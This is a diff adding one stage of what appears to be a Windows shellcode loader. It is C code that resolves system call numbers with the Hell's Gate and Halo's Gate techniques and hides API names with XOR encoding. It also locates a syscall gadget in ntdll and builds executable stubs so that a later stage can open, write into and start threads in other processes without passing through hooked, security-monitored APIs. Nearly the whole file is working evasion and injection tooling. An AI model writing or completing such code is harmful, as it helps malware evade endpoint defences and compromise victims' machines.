@@ -1,0 +1,418 @@
+// Slot 3: Indirect Syscall Bypass Only - Real Implementation
+// Purpose: Verify indirect syscall mechanism works, cache SSNs + gadget in ctx
+// SLOT_4 will use ctx->syscall_gadget and SSNs for actual injection
+
+#include <windows.h>
+#include <winternl.h>
+#include <stdio.h>
+
+#ifndef NTSTATUS
+typedef LONG NTSTATUS;
+#endif
+#ifndef NTAPI
+#define NTAPI __stdcall
+#endif
+
+typedef NTSTATUS (NTAPI *pNtQuerySystemTime)(PLARGE_INTEGER);
+
+typedef NTSTATUS(NTAPI* pNtAllocateVirtualMemory)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef NTSTATUS(NTAPI* pNtWriteVirtualMemory)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+typedef NTSTATUS(NTAPI* pNtProtectVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef NTSTATUS(NTAPI* pNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI* pNtOpenProcess)(PHANDLE, ACCESS_MASK, PVOID, PVOID);
+typedef NTSTATUS(NTAPI* pNtFreeVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG);
+typedef NTSTATUS(NTAPI* pNtReadVirtualMemory)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+typedef NTSTATUS(NTAPI* pNtUnmapViewOfSection)(HANDLE, PVOID);
+typedef NTSTATUS(NTAPI* pNtQueryInformationProcess)(HANDLE, DWORD, PVOID, ULONG, PULONG);
+
+// Khai báo typedef cho các hàm resolve động
+typedef BOOL (WINAPI *pfnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL (WINAPI *pfnFlushInstructionCache)(HANDLE, LPCVOID, SIZE_T);
+
+static pNtAllocateVirtualMemory   g_pfnSysAlloc   = NULL;
+static pNtWriteVirtualMemory      g_pfnSysWrite   = NULL;
+static pNtProtectVirtualMemory    g_pfnSysProtect = NULL;
+static pNtCreateThreadEx          g_pfnSysThread  = NULL;
+static pNtOpenProcess             g_pfnSysOpen    = NULL;
+static pNtFreeVirtualMemory       g_pfnSysFree    = NULL;
+static pNtReadVirtualMemory       g_pfnSysRead    = NULL;
+static pNtUnmapViewOfSection      g_pfnSysUnmap   = NULL;
+static pNtQueryInformationProcess g_pfnSysQuery   = NULL;
+
+static LPVOID syscall_alloc_buffer(HANDLE hProcess, SIZE_T size, DWORD protect) {
+    if (!g_pfnSysAlloc) return NULL;
+    PVOID base = NULL;
+    SIZE_T regSize = size;
+    NTSTATUS status = g_pfnSysAlloc(hProcess, &base, 0, &regSize, MEM_COMMIT | MEM_RESERVE, protect);
+    return (status == 0) ? base : NULL;
+}
+
+static BOOL syscall_write_buffer(HANDLE hProcess, LPVOID targetAddr, LPCVOID buffer, SIZE_T size) {
+    if (!g_pfnSysWrite) return FALSE;
+    SIZE_T written = 0;
+    NTSTATUS status = g_pfnSysWrite(hProcess, targetAddr, (PVOID)buffer, size, &written);
+    return (status == 0 && written == size);
+}
+
+static BOOL syscall_protect_buffer(HANDLE hProcess, LPVOID targetAddr, SIZE_T size, DWORD newProtect, DWORD* oldProtect) {
+    if (!g_pfnSysProtect) return FALSE;
+    PVOID base = targetAddr;
+    SIZE_T regSize = size;
+    ULONG oldP = 0;
+    NTSTATUS status = g_pfnSysProtect(hProcess, &base, &regSize, newProtect, &oldP);
+    if (oldProtect) *oldProtect = oldP;
+    return (status == 0);
+}
+
+static HANDLE syscall_spawn_thread(HANDLE hProcess, LPVOID startRoutine, LPVOID param) {
+    if (!g_pfnSysThread) return NULL;
+    HANDLE hThread = NULL;
+    NTSTATUS status = g_pfnSysThread(&hThread, THREAD_ALL_ACCESS, NULL, hProcess, startRoutine, param, FALSE, 0, 0, 0, NULL);
+    return (status == 0) ? hThread : NULL;
+}
+
+// Extended primitives so Slot 4 never falls back to hooked Win32 APIs
+static LPVOID syscall_alloc_buffer_at(HANDLE hProcess, LPVOID baseAddr, SIZE_T size, DWORD protect) {
+    if (!g_pfnSysAlloc) return NULL;
+    PVOID base = baseAddr;
+    SIZE_T regSize = size;
+    NTSTATUS status = g_pfnSysAlloc(hProcess, &base, 0, &regSize, MEM_COMMIT | MEM_RESERVE, protect);
+    return (status == 0) ? base : NULL;
+}
+static BOOL syscall_free_buffer(HANDLE hProcess, LPVOID targetAddr) {
+    if (!g_pfnSysFree) return FALSE;
+    PVOID base = targetAddr;
+    SIZE_T regSize = 0;
+    NTSTATUS status = g_pfnSysFree(hProcess, &base, &regSize, MEM_RELEASE);
+    return (status == 0);
+}
+static BOOL syscall_read_buffer(HANDLE hProcess, LPCVOID sourceAddr, LPVOID buffer, SIZE_T size) {
+    if (!g_pfnSysRead) return FALSE;
+    SIZE_T read = 0;
+    NTSTATUS status = g_pfnSysRead(hProcess, (PVOID)sourceAddr, buffer, size, &read);
+    return (status == 0 && read == size);
+}
+static HANDLE syscall_open_target(DWORD access, DWORD pid) {
+    if (!g_pfnSysOpen) return NULL;
+    HANDLE hProcess = NULL;
+    // OBJECT_ATTRIBUTES { Length=48, RootDirectory=0, ObjectName=0, Attributes=0x40, SD=0, QoS=0 }
+    BYTE oa[48];
+    memset(oa, 0, sizeof(oa));
+    *(ULONG*)oa = 48;
+    *(ULONG*)(oa + 24) = 0x40; // OBJ_CASE_INSENSITIVE
+    // CLIENT_ID { UniqueProcess = pid, UniqueThread = 0 }
+    BYTE cid[16];
+    memset(cid, 0, sizeof(cid));
+    *(ULONG_PTR*)(cid + 0) = (ULONG_PTR)pid;
+    NTSTATUS status = g_pfnSysOpen(&hProcess, access, oa, cid);
+    return (status == 0) ? hProcess : NULL;
+}
+static LONG syscall_nt_unmap_view(HANDLE hProcess, PVOID baseAddress) {
+    if (!g_pfnSysUnmap) return (LONG)0xC0000001L;
+    return (LONG)g_pfnSysUnmap(hProcess, baseAddress);
+}
+static LONG syscall_nt_query_info_process(HANDLE hProcess, DWORD infoClass, PVOID buf, ULONG bufLen, PULONG retLen) {
+    if (!g_pfnSysQuery) return (LONG)0xC0000001L;
+    return (LONG)g_pfnSysQuery(hProcess, infoClass, buf, bufLen, retLen);
+}
+
+// === Helper: Resolve SSN via Hell's Gate + Halo's Gate cascade ===
+typedef struct {
+    DWORD ssn;
+    DWORD method;  // 1=hell_gate, 2=halo_gate, 3=count, 4=fresh_ntdll
+} SSN_RESULT;
+
+// Hàm nhận vào chuỗi đã mã hóa thay vì plaintext
+SSN_RESULT resolve_ssn(const unsigned char* enc_func, size_t len) {
+    SSN_RESULT result = {0, 0};
+    char funcName[64];
+    
+    // Giải mã tên hàm
+    decode_str_simple(funcName, enc_func, len, 0x5B);
+
+    // Giải mã "ntdll.dll"
+    const unsigned char enc_ntdll[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    char s_ntdll[16];
+    decode_str_simple(s_ntdll, enc_ntdll, sizeof(enc_ntdll), 0x5B);
+
+    HMODULE hNtdll = GetModuleHandleA(s_ntdll);
+    if (!hNtdll) return result;
+
+    BYTE* addr = (BYTE*)GetProcAddress(hNtdll, funcName);
+    if (!addr) return result;
+
+    // Strategy 1: Hell's Gate
+    BYTE* stub = addr;
+    if (stub[0] == 0x8B && stub[1] == 0xFF) stub += 2;  // Skip hotpatch
+
+    if (stub[0] == 0x4C && stub[1] == 0x8B && stub[2] == 0xD1 && stub[3] == 0xB8) {
+        result.ssn = *(DWORD*)(stub + 4);
+        result.method = 1;
+        DBG("[DEBUG] SSN resolved via Hell's Gate\n");
+        return result;
+    }
+
+    // Strategy 2: Halo's Gate
+    if (stub[0] == 0xE9) {
+        DBG("[DEBUG] Function hooked, trying Halo's Gate\n");
+        PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)hNtdll;
+        PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)((BYTE*)hNtdll + dos->e_lfanew);
+        BYTE* textStart = NULL;
+        BYTE* textEnd = NULL;
+        PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+        for (WORD s = 0; s < nt->FileHeader.NumberOfSections; s++, sec++) {
+            if (memcmp(sec->Name, ".text", 5) == 0) {
+                textStart = (BYTE*)hNtdll + sec->VirtualAddress;
+                textEnd = textStart + sec->Misc.VirtualSize;
+                break;
+            }
+        }
+        if (!textStart) return result;
+
+        for (int idx = 1; idx <= 128; idx++) {
+            BYTE* prev = stub - (idx * 0x20);
+            if (prev >= textStart && prev + 8 <= textEnd) {
+                BYTE* prevClean = prev;
+                if (prevClean[0] == 0x8B && prevClean[1] == 0xFF) prevClean += 2;
+                if (prevClean[0] == 0x4C && prevClean[1] == 0x8B && prevClean[2] == 0xD1 && prevClean[3] == 0xB8) {
+                    DWORD candidate_ssn = *(DWORD*)(prevClean + 4) + idx;
+                    if (candidate_ssn < 0x300) {
+                        result.ssn = candidate_ssn; result.method = 2; return result;
+                    }
+                }
+            }
+            BYTE* next = stub + (idx * 0x20);
+            if (next >= textStart && next + 8 <= textEnd) {
+                BYTE* nextClean = next;
+                if (nextClean[0] == 0x8B && nextClean[1] == 0xFF) nextClean += 2;
+                if (nextClean[0] == 0x4C && nextClean[1] == 0x8B && nextClean[2] == 0xD1 && nextClean[3] == 0xB8) {
+                    DWORD next_ssn = *(DWORD*)(nextClean + 4);
+                    if (next_ssn >= (DWORD)idx) {
+                        DWORD candidate_ssn = next_ssn - idx;
+                        if (candidate_ssn < 0x300) {
+                            result.ssn = candidate_ssn; result.method = 2; return result;
+                        }
+                    }
+                }
+            }
+        }
+    }
+    return result;
+}
+
+// Hàm tìm Gadget với chuỗi mã hóa
+PVOID find_syscall_gadget() {
+    const unsigned char enc_ntdll[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    char s_ntdll[16];
+    decode_str_simple(s_ntdll, enc_ntdll, sizeof(enc_ntdll), 0x5B);
+
+    HMODULE hNtdll = GetModuleHandleA(s_ntdll);
+    if (!hNtdll) return NULL;
+
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)hNtdll;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)((BYTE*)hNtdll + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+    PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+    
+    for (WORD s = 0; s < nt->FileHeader.NumberOfSections; s++, sec++) {
+        if (memcmp(sec->Name, ".text", 5) != 0) continue;
+        BYTE* start = (BYTE*)hNtdll + sec->VirtualAddress;
+        DWORD size  = sec->Misc.VirtualSize;
+        if (size < 3) return NULL;
+        for (DWORD i = 0; i + 3 <= size; i++) {
+            if (start[i] == 0x0F && start[i+1] == 0x05 && start[i+2] == 0xC3) {
+                return &start[i];
+            }
+        }
+    }
+    return NULL;
+}
+
+// Verify an SSN end-to-end: build a temporary indirect-syscall stub for
+// NtQuerySystemTime and confirm it returns STATUS_SUCCESS (0).
+// Call signature must match run_stage_3 usage: verify_ssn(ctx, ssn, gadget).
+BOOL verify_ssn(PayloadContext* ctx, DWORD ssn, PVOID gadget) {
+    if (!ctx || ssn == 0 || ssn > 0x1000 || !gadget) return FALSE;
+
+    // mov r10, rcx ; mov eax, <ssn> ; jmp [rip+0] ; dq <gadget>
+    BYTE stub[] = {
+        0x4C, 0x8B, 0xD1,
+        0xB8, 0x00, 0x00, 0x00, 0x00,
+        0xFF, 0x25, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+    };
+    *(DWORD*)(stub + 4) = ssn;
+    *(DWORD_PTR*)(stub + 14) = (DWORD_PTR)gadget;
+
+    LPVOID mem = ctx->alloc_local
+        ? ctx->alloc_local(sizeof(stub), PAGE_READWRITE)
+        : NULL;
+    if (!mem) return FALSE;
+
+    memcpy(mem, stub, sizeof(stub));
+
+    // RW -> RX before execution (W^X)
+    const unsigned char enc_vp[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f };
+    pfnVirtualProtect fnVP = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+    DWORD oldP = 0;
+    if (fnVP) fnVP(mem, sizeof(stub), PAGE_EXECUTE_READ, &oldP);
+
+    typedef NTSTATUS(NTAPI* pNtQST)(PLARGE_INTEGER);
+    LARGE_INTEGER t;
+    memset(&t, 0, sizeof(t));
+    NTSTATUS status = ((pNtQST)mem)(&t);
+
+    if (ctx->free_local) {
+        ctx->free_local(mem);
+    }
+
+    return (status == 0);
+}
+
+// Sửa lại run_stage_3 để dùng các mảng mã hóa
+void run_stage_3(PayloadContext* ctx) {
+    DBG("[STAGE_3: Indirect Syscall Bypass Only - Verification]\n");
+
+#ifndef _WIN64
+    DBG("[DEBUG] Indirect syscall is x64 architecture only - passing stage on x86\n");
+    ctx->stage_3_ok = true;
+    return;
+#endif
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+#endif
+    
+    PVOID gadget = find_syscall_gadget();
+    if (!gadget) {
+        // P1-06: degraded mode - Slot 4 sẽ fallback về Win32 API (ctx defaults)
+        DBG("[DEBUG] FAILED: no syscall;ret gadget found - degraded\n");
+        ctx->indirect_syscall_ready = false;
+        ctx->stage_3_ok = true;
+        record_checkpoint("STAGE_3_DEGRADED");
+        return;
+    }
+    DBG("[DEBUG] Found syscall;ret gadget at %p\n", gadget);
+
+    // "NtQuerySystemTime" mã hóa (Key 0x5B)
+    const unsigned char enc_query_time[] = { 0x15, 0x2F, 0x0A, 0x2E, 0x3E, 0x29, 0x22, 0x08, 0x22, 0x28, 0x2F, 0x3E, 0x36, 0x0F, 0x32, 0x36, 0x3E }; // NtQuerySystemTime
+    SSN_RESULT ssnRes = resolve_ssn(enc_query_time, sizeof(enc_query_time));
+
+    if (ssnRes.ssn == 0) {
+        DBG("[DEBUG] FATAL: cannot resolve NtQuerySystemTime SSN - degraded\n");
+        ctx->indirect_syscall_ready = false;
+        ctx->stage_3_ok = true;
+        record_checkpoint("STAGE_3_DEGRADED");
+        return;
+    }
+
+    if (!verify_ssn(ctx, ssnRes.ssn, gadget)) {
+        DBG("[DEBUG] FATAL: SSN verification failed - degraded\n");
+        ctx->indirect_syscall_ready = false;
+        ctx->stage_3_ok = true;
+        record_checkpoint("STAGE_3_DEGRADED");
+        return;
+    }
+
+    // Nt syscalls needed for full Slot-4 primitive coverage
+    const unsigned char enc_alloc[]   = { 0x15, 0x2F, 0x1A, 0x37, 0x37, 0x34, 0x38, 0x3A, 0x2F, 0x3E, 0x0D, 0x32, 0x29, 0x2F, 0x2E, 0x3A, 0x37, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // NtAllocateVirtualMemory
+    const unsigned char enc_write[]   = { 0x15, 0x2F, 0x0C, 0x29, 0x32, 0x2F, 0x3E, 0x0D, 0x32, 0x29, 0x2F, 0x2E, 0x3A, 0x37, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // NtWriteVirtualMemory
+    const unsigned char enc_thread[]  = { 0x15, 0x2F, 0x18, 0x29, 0x3E, 0x3A, 0x2F, 0x3E, 0x0F, 0x33, 0x29, 0x3E, 0x3A, 0x3F, 0x1E, 0x23 }; // NtCreateThreadEx
+    const unsigned char enc_protect[] = { 0x15, 0x2F, 0x0B, 0x29, 0x34, 0x2F, 0x3E, 0x38, 0x2F, 0x0D, 0x32, 0x29, 0x2F, 0x2E, 0x3A, 0x37, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // NtProtectVirtualMemory
+    const unsigned char enc_openp[]   = { 0x15, 0x2F, 0x14, 0x2B, 0x3E, 0x35, 0x0B, 0x29, 0x34, 0x38, 0x3E, 0x28, 0x28 }; // NtOpenProcess
+    const unsigned char enc_freevm[]  = { 0x15, 0x2F, 0x1D, 0x29, 0x3E, 0x3E, 0x0D, 0x32, 0x29, 0x2F, 0x2E, 0x3A, 0x37, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // NtFreeVirtualMemory
+    const unsigned char enc_readvm[]  = { 0x15, 0x2F, 0x09, 0x3E, 0x3A, 0x3F, 0x0D, 0x32, 0x29, 0x2F, 0x2E, 0x3A, 0x37, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // NtReadVirtualMemory
+    const unsigned char enc_unmap[]   = { 0x15, 0x2F, 0x0E, 0x35, 0x36, 0x3A, 0x2B, 0x0D, 0x32, 0x3E, 0x2C, 0x14, 0x3D, 0x08, 0x3E, 0x38, 0x2F, 0x32, 0x34, 0x35 }; // NtUnmapViewOfSection
+    const unsigned char enc_qip[]     = { 0x15, 0x2F, 0x0A, 0x2E, 0x3E, 0x29, 0x22, 0x12, 0x35, 0x3D, 0x34, 0x29, 0x36, 0x3A, 0x2F, 0x32, 0x34, 0x35, 0x0B, 0x29, 0x34, 0x38, 0x3E, 0x28, 0x28 }; // NtQueryInformationProcess
+
+    DWORD ssnAlloc   = resolve_ssn(enc_alloc, sizeof(enc_alloc)).ssn;
+    DWORD ssnWrite   = resolve_ssn(enc_write, sizeof(enc_write)).ssn;
+    DWORD ssnThread  = resolve_ssn(enc_thread, sizeof(enc_thread)).ssn;
+    DWORD ssnProtect = resolve_ssn(enc_protect, sizeof(enc_protect)).ssn;
+    DWORD ssnOpen    = resolve_ssn(enc_openp, sizeof(enc_openp)).ssn;
+    DWORD ssnFree    = resolve_ssn(enc_freevm, sizeof(enc_freevm)).ssn;
+    DWORD ssnRead    = resolve_ssn(enc_readvm, sizeof(enc_readvm)).ssn;
+    DWORD ssnUnmap   = resolve_ssn(enc_unmap, sizeof(enc_unmap)).ssn;
+    DWORD ssnQuery   = resolve_ssn(enc_qip, sizeof(enc_qip)).ssn;
+
+    #define SSN_MAX_SAFE 0x400
+    // Core 4 are required; extended 5 are optional (Slot 4 falls back to Win32 for those)
+    if (ssnAlloc == 0 || ssnWrite == 0 || ssnThread == 0 || ssnProtect == 0 ||
+        ssnAlloc > SSN_MAX_SAFE || ssnWrite > SSN_MAX_SAFE ||
+        ssnThread > SSN_MAX_SAFE || ssnProtect > SSN_MAX_SAFE) {
+        DBG("[DEBUG] Critical SSN missing or invalid - degraded (Win32 fallback)\n");
+        ctx->indirect_syscall_ready = false;
+        ctx->stage_3_ok = true; // Slot 4 dùng default Win32 API wrappers
+        record_checkpoint("STAGE_3_DEGRADED");
+    } else {
+        ctx->ssn_alloc = ssnAlloc;
+        ctx->ssn_write = ssnWrite;
+        ctx->ssn_thread = ssnThread;
+        ctx->ssn_protect = ssnProtect;
+        ctx->syscall_gadget = gadget;
+        ctx->indirect_syscall_ready = true;
+
+        // Stub order must match PREP_STUB slots below
+        const DWORD ssns[9] = { ssnAlloc, ssnWrite, ssnProtect, ssnThread,
+                                ssnOpen, ssnFree, ssnRead, ssnUnmap, ssnQuery };
+        const int   valid[9] = { 1, 1, 1, 1,
+                                 ssnOpen != 0, ssnFree != 0, ssnRead != 0,
+                                 ssnUnmap != 0, ssnQuery != 0 };
+
+        BYTE stubTemplate[] = {
+            0x4C, 0x8B, 0xD1, 0xB8, 0x00, 0x00, 0x00, 0x00,
+            0xFF, 0x25, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+        };
+        const SIZE_T stubStride = sizeof(stubTemplate);
+        LPVOID pStubs = ctx->alloc_local ? ctx->alloc_local(stubStride * 9, PAGE_READWRITE) : NULL;
+        if (pStubs) {
+            for (int i = 0; i < 9; i++) {
+                BYTE* dest = (BYTE*)pStubs + (i * stubStride);
+                if (!valid[i]) continue;
+                memcpy(dest, stubTemplate, sizeof(stubTemplate));
+                *(DWORD*)(dest + 4) = ssns[i];
+                *(DWORD_PTR*)(dest + 14) = (DWORD_PTR)gadget;
+            }
+
+            const unsigned char enc_vp[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f };
+            const unsigned char enc_fic[] = { 0x1d, 0x37, 0x2e, 0x28, 0x33, 0x12, 0x35, 0x28, 0x2f, 0x29, 0x2e, 0x38, 0x2f, 0x32, 0x34, 0x35, 0x18, 0x3a, 0x38, 0x33, 0x3e };
+            pfnVirtualProtect fnVP = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+            pfnFlushInstructionCache fnFIC = (pfnFlushInstructionCache)resolve_core_api(enc_fic, sizeof(enc_fic));
+
+            DWORD oldP = 0;
+            if (fnVP) fnVP(pStubs, stubStride * 9, PAGE_EXECUTE_READ, &oldP);
+            if (fnFIC) fnFIC(GetCurrentProcess(), pStubs, stubStride * 9);
+
+            g_pfnSysAlloc   = (pNtAllocateVirtualMemory)((BYTE*)pStubs + (stubStride * 0));
+            g_pfnSysWrite   = (pNtWriteVirtualMemory)((BYTE*)pStubs + (stubStride * 1));
+            g_pfnSysProtect = (pNtProtectVirtualMemory)((BYTE*)pStubs + (stubStride * 2));
+            g_pfnSysThread  = (pNtCreateThreadEx)((BYTE*)pStubs + (stubStride * 3));
+            g_pfnSysOpen    = valid[4] ? (pNtOpenProcess)((BYTE*)pStubs + (stubStride * 4)) : NULL;
+            g_pfnSysFree    = valid[5] ? (pNtFreeVirtualMemory)((BYTE*)pStubs + (stubStride * 5)) : NULL;
+            g_pfnSysRead    = valid[6] ? (pNtReadVirtualMemory)((BYTE*)pStubs + (stubStride * 6)) : NULL;
+            g_pfnSysUnmap   = valid[7] ? (pNtUnmapViewOfSection)((BYTE*)pStubs + (stubStride * 7)) : NULL;
+            g_pfnSysQuery   = valid[8] ? (pNtQueryInformationProcess)((BYTE*)pStubs + (stubStride * 8)) : NULL;
+
+            ctx->alloc_buffer        = syscall_alloc_buffer;
+            ctx->write_buffer        = syscall_write_buffer;
+            ctx->protect_buffer      = syscall_protect_buffer;
+            ctx->spawn_thread        = syscall_spawn_thread;
+            if (g_pfnSysAlloc) ctx->alloc_buffer_at = syscall_alloc_buffer_at;
+            if (g_pfnSysFree)  ctx->free_buffer    = syscall_free_buffer;
+            if (g_pfnSysRead)  ctx->read_buffer    = syscall_read_buffer;
+            if (g_pfnSysOpen)   ctx->open_target          = syscall_open_target;
+            if (g_pfnSysUnmap)  ctx->nt_unmap_view        = syscall_nt_unmap_view;
+            if (g_pfnSysQuery)  ctx->nt_query_info_process = syscall_nt_query_info_process;
+            // alloc_local/free_local intentionally stay on Win32 VirtualAlloc/Free:
+            // local heap ops carry no remote-injection signal.
+            DBG("[DEBUG] Indirect Syscall primitives bound to ctx (extended coverage)\n");
+        }
+        ctx->stage_3_ok = true;
+    }
+    #undef SSN_MAX_SAFE
+    // Không in checkpoint ở đây, main() đã làm việc đó
+}
